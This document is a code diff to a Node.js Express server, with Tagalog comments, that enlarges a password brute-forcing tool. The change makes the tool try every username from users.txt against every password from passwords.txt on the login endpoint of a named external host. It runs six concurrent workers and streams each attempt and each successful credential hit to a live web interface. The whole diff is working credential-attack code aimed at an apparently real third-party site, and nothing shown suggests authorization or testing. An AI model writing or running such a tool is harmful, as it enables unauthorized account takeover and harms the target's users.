@@ -1,4 +1,6 @@
 import fs from 'node:fs/promises';
+import http from 'node:http';
+import https from 'node:https';
 import path from 'node:path';
 import { fileURLToPath } from 'node:url';
 import express from 'express';
@@ -14,9 +16,14 @@ const TARGET_ORIGIN = 'https://vision.hmwsinc.com:4200';
 const USERS_PATH = path.join(__dirname, 'users.txt');
 const PASSWORDS_PATH = path.join(__dirname, 'passwords.txt');
 
+const CONCURRENCY_LIMIT = 6;
+const BATCH_DELAY_MS = 50;
+
 const httpClient = axios.create({
   baseURL: TARGET_ORIGIN,
-  timeout: 15000,
+  timeout: 8000,
+  httpAgent: new http.Agent({ keepAlive: true, maxSockets: CONCURRENCY_LIMIT }),
+  httpsAgent: new https.Agent({ keepAlive: true, maxSockets: CONCURRENCY_LIMIT }),
   headers: {
     Accept: 'application/json, text/plain, */*',
     'X-Requested-With': 'XMLHttpRequest',
@@ -148,6 +155,198 @@ async function fetchRootHtml(cookieString) {
   });
 }
 
+function sleep(ms) {
+  return new Promise((resolve) => setTimeout(resolve, ms));
+}
+
+function sendSseEvent(res, eventName, data) {
+  if (res.writableEnded) return;
+  res.write(`event: ${eventName}\n`);
+  res.write(`data: ${JSON.stringify(data)}\n\n`);
+}
+
+// Sinusubukan ang lahat ng passwords para sa ISANG username nang may live progress callback
+async function testAllPasswordsForUser(
+  username,
+  userIndex,
+  totalUsers,
+  passwords,
+  concurrency = CONCURRENCY_LIMIT,
+  onProgress = () => {}
+) {
+  let cursor = 0;
+  let successCount = 0;
+  let failedCount = 0;
+  const matchedList = [];
+
+  async function worker() {
+    while (true) {
+      const currentIndex = cursor++;
+      if (currentIndex >= passwords.length) {
+        break;
+      }
+
+      const passwordLine = currentIndex + 1; // 1-based line number sa passwords.txt
+      const candidatePassword = passwords[currentIndex];
+
+      onProgress({
+        type: 'attempt',
+        username,
+        userIndex: userIndex + 1,
+        totalUsers,
+        passwordLine,
+        totalPasswords: passwords.length,
+        password: candidatePassword,
+      });
+
+      try {
+        const loginResult = await requestLogin(username, candidatePassword);
+        const isValid = evaluateLoginResult(loginResult.data, loginResult.status);
+
+        if (isValid) {
+          await fetchRootHtml(loginResult.cookieString).catch(() => {});
+          successCount += 1;
+          const hit = {
+            username,
+            password: candidatePassword,
+            passwordLine,
+          };
+          matchedList.push(hit);
+
+          onProgress({
+            type: 'hit',
+            hit,
+            successCount,
+            failedCount,
+          });
+        } else {
+          failedCount += 1;
+        }
+      } catch (err) {
+        console.error(
+          `[${username}] Error on password line #${passwordLine}:`,
+          err.message
+        );
+        failedCount += 1;
+      }
+
+      onProgress({
+        type: 'tick',
+        username,
+        userIndex: userIndex + 1,
+        totalUsers,
+        passwordLine,
+        totalPasswords: passwords.length,
+        successCount,
+        failedCount,
+      });
+
+      if (BATCH_DELAY_MS > 0) {
+        await sleep(BATCH_DELAY_MS);
+      }
+    }
+  }
+
+  const workers = Array.from(
+    { length: Math.min(concurrency, passwords.length) },
+    () => worker()
+  );
+
+  await Promise.all(workers);
+
+  return { successCount, failedCount, matchedList };
+}
+
+// Live SSE endpoint para makita sa UI ang bawat linya ng passwords.txt habang tumatakbo
+app.get('/api/stream-login', async (req, res) => {
+  res.setHeader('Content-Type', 'text/event-stream; charset=utf-8');
+  res.setHeader('Cache-Control', 'no-cache, no-transform');
+  res.setHeader('Connection', 'keep-alive');
+  res.flushHeaders?.();
+
+  let clientClosed = false;
+  req.on('close', () => {
+    clientClosed = true;
+  });
+
+  let users = [];
+  let passwords = [];
+
+  try {
+    ({ users, passwords } = await loadCredentialsFromFiles());
+  } catch {
+    sendSseEvent(res, 'error', {
+      error: 'Hindi mabasa ang users.txt o passwords.txt.',
+    });
+    return res.end();
+  }
+
+  if (users.length === 0 || passwords.length === 0) {
+    sendSseEvent(res, 'error', {
+      error: 'Walang laman ang users.txt o passwords.txt.',
+    });
+    return res.end();
+  }
+
+  let totalSuccess = 0;
+  let totalFailed = 0;
+  const allMatched = [];
+
+  sendSseEvent(res, 'start', {
+    totalUsers: users.length,
+    totalPasswords: passwords.length,
+  });
+
+  for (let uIdx = 0; uIdx < users.length; uIdx++) {
+    if (clientClosed) break;
+
+    const username = users[uIdx];
+    sendSseEvent(res, 'user-start', {
+      username,
+      userIndex: uIdx + 1,
+      totalUsers: users.length,
+      totalPasswords: passwords.length,
+    });
+
+    const result = await testAllPasswordsForUser(
+      username,
+      uIdx,
+      users.length,
+      passwords,
+      CONCURRENCY_LIMIT,
+      (ev) => {
+        if (clientClosed) return;
+        if (ev.type === 'attempt') {
+          sendSseEvent(res, 'attempt', ev);
+        } else if (ev.type === 'hit') {
+          totalSuccess += 1;
+          allMatched.push(ev.hit);
+          sendSseEvent(res, 'hit', {
+            hit: ev.hit,
+            totalSuccess,
+            totalFailed,
+          });
+        } else if (ev.type === 'tick') {
+          // Binibilang nang live sa outer loop
+        }
+      }
+    );
+
+    totalFailed += result.failedCount;
+    sendSseEvent(res, 'counts', {
+      totalSuccess,
+      totalFailed,
+    });
+  }
+
+  sendSseEvent(res, 'done', {
+    totalSuccess,
+    totalFailed,
+    matchedList: allMatched,
+  });
+  res.end();
+});
+
 app.post('/api/trigger-login', async (req, res) => {
   let users = [];
   let passwords = [];
@@ -172,37 +371,30 @@ app.post('/api/trigger-login', async (req, res) => {
     });
   }
 
-  // Unang username row lang muna, at row by row sa passwords.txt
-  const targetUser = users[0];
-  let successCount = 0;
-  let failedCount = 0;
-  const matchedList = [];
+  let totalSuccess = 0;
+  let totalFailed = 0;
+  const allMatched = [];
 
-  for (const candidatePassword of passwords) {
-    try {
-      const loginResult = await requestLogin(targetUser, candidatePassword);
-      const isValid = evaluateLoginResult(loginResult.data, loginResult.status);
-
-      if (isValid) {
-        await fetchRootHtml(loginResult.cookieString).catch(() => {});
-        successCount += 1;
-        matchedList.push({
-          username: targetUser,
-          password: candidatePassword,
-        });
-      } else {
-        failedCount += 1;
-      }
-    } catch {
-      failedCount += 1;
-    }
+  for (let uIdx = 0; uIdx < users.length; uIdx++) {
+    const username = users[uIdx];
+    const result = await testAllPasswordsForUser(
+      username,
+      uIdx,
+      users.length,
+      passwords,
+      CONCURRENCY_LIMIT
+    );
+    totalSuccess += result.successCount;
+    totalFailed += result.failedCount;
+    allMatched.push(...result.matchedList);
   }
 
   return res.json({
-    activeUser: targetUser,
-    successCount,
-    failedCount,
-    matchedList,
+    usersProcessed: users.length,
+    passwordsPerUser: passwords.length,
+    successCount: totalSuccess,
+    failedCount: totalFailed,
+    matchedList: allMatched,
   });
 });
 
